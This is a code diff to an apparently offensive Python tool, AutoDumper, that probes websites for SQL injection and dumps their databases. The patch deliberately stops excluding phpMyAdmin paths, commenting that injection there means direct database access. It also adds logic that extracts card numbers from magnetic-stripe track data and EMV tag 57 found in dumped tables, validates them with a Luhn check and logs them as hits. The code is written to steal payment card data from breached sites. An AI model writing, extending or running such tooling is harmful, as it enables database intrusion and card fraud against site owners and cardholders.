@@ -641,8 +641,9 @@ class AutoDumper:
         }
         _skip_extensions = (".js", ".css", ".jpg", ".jpeg", ".png", ".gif",
                            ".svg", ".ico", ".woff", ".woff2", ".ttf", ".pdf")
+        # NOTE: /phpmyadmin/ intentionally NOT skipped — SQLi there = direct DB access
         _skip_paths = ("/wp-login", "/wp-admin/admin-ajax", "/xmlrpc.php",
-                       "/administrator/", "/phpmyadmin/")
+                       "/administrator/")
         
         try:
             from urllib.parse import urlparse as _urlparse
@@ -1359,18 +1360,34 @@ class AutoDumper:
                                 })
 
                     # v5.0: Track data / magnetic stripe scan
+                    # v9.5: Extract PAN from track data and validate with Luhn
                     for track_pattern, track_type in ALL_TRACK_PATTERNS:
                         for track_match in track_pattern.finditer(val_str):
                             track_raw = track_match.group()
-                            parsed.cards.append({
-                                'number': track_raw,
-                                'network': track_type,
-                                'table': table_name,
-                                'column': col,
-                                'source': 'track_data',
-                                'track_type': track_type,
-                            })
-                            logger.info(f"🔥 {track_type} track data found in {table_name}.{col}")
+                            # Extract PAN digits from track data for Luhn validation
+                            _pan = ''
+                            if track_type == 'Track1' and '%B' in track_raw.upper():
+                                _pan = re.sub(r'[^0-9]', '', track_raw.split('^')[0].replace('%B', '').replace('%b', ''))
+                            elif track_type in ('Track2', 'Track2Raw'):
+                                _pan = re.sub(r'[^0-9]', '', track_raw.split('=')[0].split('D')[0].lstrip(';'))
+                            elif track_type == 'EMV_Tag57':
+                                # Tag 57 hex: skip tag+length bytes, PAN is BCD-encoded
+                                _hex = track_raw[4:]  # skip '57XX'
+                                _pan = re.sub(r'[^0-9]', '', _hex.replace('F', '').replace('f', ''))
+
+                            if _pan and _luhn_check(_pan):
+                                parsed.cards.append({
+                                    'number': track_raw,
+                                    'pan': _pan,
+                                    'network': track_type,
+                                    'table': table_name,
+                                    'column': col,
+                                    'source': 'track_data',
+                                    'track_type': track_type,
+                                })
+                                logger.info(f"🔥 {track_type} track data (Luhn ✓) found in {table_name}.{col}")
+                            elif _pan:
+                                logger.debug(f"[Track] {track_type} in {table_name}.{col} failed Luhn — skipping")
 
     def _identify_hash(self, value: str) -> Optional[Tuple[str, str]]:
         """Identify hash type from value."""
